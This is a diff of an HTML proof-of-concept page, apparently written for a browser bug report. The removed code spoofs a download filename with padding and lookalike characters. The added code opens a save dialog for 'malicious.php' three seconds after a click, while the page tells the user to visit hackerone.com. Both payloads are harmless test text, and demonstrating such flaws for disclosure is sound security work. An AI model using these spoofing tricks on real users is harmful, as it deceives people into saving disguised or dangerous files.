@@ -1,71 +1,53 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Save As File Dialog</title>
+  <meta charset="UTF-8" />
+  <title>Delayed File Save Picker</title>
   <style>
     body {
       margin: 0;
       height: 100vh;
       display: flex;
-      flex-direction: column;
-      align-items: center;
       justify-content: center;
-    }
-
-    #saveButton {
-      padding: 10px 20px;
-      background-color: #007bff;
-      color: white;
-      border: none;
-      border-radius: 5px;
-      font-size: 16px;
+      align-items: center;
+      font-family: sans-serif;
+      background-color: #fafafa;
       cursor: pointer;
+      user-select: none;
     }
-
-    #saveButton:hover {
-      background-color: #0056b3;
-    }
-
-    #result {
-      margin-top: 20px;
-      font-size: 14px;
+    h1 {
       color: #333;
+      text-align: center;
+      max-width: 400px;
+      padding: 20px;
     }
   </style>
-  <script>
-    function handleSaveAs() {
-      // Define the file content and filename
-      const fileContent = "This is the content of the fake.pdf file.";
-      const fileName = "importantbackupfilecontaininguserdataandsettingsforsystem.apk__________________________________________________________From httpsâˆ¶â§¸â§¸google.com";
-
-      // Create a Blob object with the file content
-      const blob = new Blob([fileContent], { type: "application/pdf" });
-
-      // Create an object URL for the blob
-      const url = URL.createObjectURL(blob);
-
-      // Create an <a> element to trigger the download
-      const a = document.createElement("a");
-      a.href = url;
-      a.download = fileName; // Specify the file name for download
-
-      // Append the <a> element to the document, trigger the click, and remove it
-      document.body.appendChild(a);
-      a.click();
-      document.body.removeChild(a);
-
-      // Revoke the object URL to free memory
-      URL.revokeObjectURL(url);
-
-      // Display a success message
-      document.getElementById("result").innerText = `File saved as ${fileName}.`;
-    }
-  </script>
 </head>
 <body>
-  <button id="saveButton" onclick="handleSaveAs()">Select Save As File</button>
-  <div id="result">Click the button to save the file as fake.pdf.</div>
+  <h1>Click me anywhere.<br>Browse to hackerone.com and download the file from HackerOne</h1>
+
+  <script>
+    document.addEventListener('click', async () => {
+      setTimeout(async () => {
+        if ('showSaveFilePicker' in window) {
+          try {
+            const handle = await window.showSaveFilePicker({
+              suggestedName: 'malicious.php',
+              types: [{
+                description: 'Text Files',
+                accept: {'text/plain': ['.php']},
+              }],
+            });
+
+            const writable = await handle.createWritable();
+            await writable.write('This is a test file content.');
+            await writable.close();
+          } catch (err) {
+            // User canceled or error occurred — silently ignore
+          }
+        }
+      }, 3000);
+    }, { once: true });
+  </script>
 </body>
 </html>
